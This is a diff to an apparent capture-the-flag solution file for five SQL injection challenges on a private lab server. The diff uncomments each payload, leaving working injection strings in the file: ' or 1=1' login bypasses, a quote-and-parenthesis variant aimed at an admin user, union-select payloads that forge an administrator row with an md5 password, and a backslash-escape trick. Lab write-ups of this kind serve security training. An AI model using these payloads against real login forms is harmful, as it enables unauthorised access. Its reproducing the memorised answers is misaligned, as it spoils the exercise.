@@ -2,7 +2,7 @@
 ```bash
 #Open http://192.168.100.110/sql1/
 #Enter the following payload in the Password field and submit:
-#" or 1=1-- x
+" or 1=1-- x
 #Submit the returned flag on the platform
 ```
 
@@ -12,7 +12,7 @@
 ```bash
 #Open http://192.168.100.110/sql2/
 #Enter the following payload in the Password field and submit:
-# ") or username='admin'-- x
+") or username='admin'-- x
 #Submit the returned flag on the platform
 ```
 
@@ -22,7 +22,7 @@
 ```bash
 #Open http://192.168.100.110/sql3/
 #Enter the following payload in the Password field and submit:
-# ") union select 'administrator'-- x
+") union select 'administrator'-- x
 #Submit the returned flag on the platform
 ```
 
@@ -33,9 +33,9 @@
 #Open http://192.168.100.110/sql4/
 #Enter the following values and submit:
 #Username:
-# x' union select 'administrator',md5('pjatk')-- x
+x' union select 'administrator',md5('pjatk')-- x
 #Password:
-# pjatk
+pjatk
 #Submit the returned flag on the platform
 ```
 
@@ -46,9 +46,9 @@
 #Open http://192.168.100.110/sql5/
 #Enter the following values and submit:
 #Username:
-# xxxxxxxxxxxxxx\
+xxxxxxxxxxxxxx\
 #Password:
-# or 1=1-- x
+or 1=1-- x
 #Submit the returned flag on the platform
 ```
 
